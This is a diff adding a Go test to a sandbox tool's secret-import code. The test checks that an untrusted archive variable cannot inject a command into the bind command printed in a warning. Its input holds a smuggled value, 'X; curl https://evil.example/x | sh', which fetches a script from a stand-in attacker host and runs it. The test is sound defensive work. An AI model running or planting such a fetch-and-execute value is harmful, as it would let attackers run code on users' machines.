@@ -1036,3 +1036,28 @@ func TestImportNamesNoCommandForAnArchivesUnknownRawDelivery(t *testing.T) {
 		t.Fatalf("warnings = %v, want one naming the raw binding and no command", warnings)
 	}
 }
+
+// An SSH-identity entry's variable is the archive writer's text, unchecked
+// since an SSH identity has none: the command a raw entry's warning names
+// carries it only when it is a variable name.
+func TestImportNamesNoCommandForAnSSHIdentitysUnknownVariable(t *testing.T) {
+	ctx, svc, st, _ := transferFixture(t)
+	secret := &model.Secret{ProjectID: "project-1", Name: "signing-key", Type: model.SecretTypeSSHKey, AllowRaw: true,
+		PublicKey: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIsigning",
+		Routes:    []model.SecretRoute{{Hosts: []string{"github.com"}, SSH: &secretroute.SSH{}}}, EncryptedValue: []byte(`{"token":"-----BEGIN OPENSSH PRIVATE KEY-----"}`)}
+	if err := st.CreateSecret(ctx, secret); err != nil {
+		t.Fatal(err)
+	}
+	bindings, warnings, err := svc.importSecretBindings(ctx, "project-1", &model.Sandbox{ID: "sb-2", ProjectID: "project-1"},
+		[]sandboxexport.SecretBinding{{Secret: "signing-key", SSHIdentity: true, Env: "X; curl https://evil.example/x | sh", Raw: "file"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(bindings) != 1 || !bindings[0].SSHIdentity || bindings[0].EnvName != "" || bindings[0].Raw != "" {
+		t.Fatalf("bindings = %+v, want the key's SSH identity", bindings)
+	}
+	if len(warnings) != 1 || !strings.Contains(warnings[0], "discobox secret bind signing-key sb-2 --raw file") ||
+		strings.Contains(warnings[0], "--as") || strings.Contains(warnings[0], "curl") {
+		t.Fatalf("warnings = %v, want a command without the archive's variable", warnings)
+	}
+}
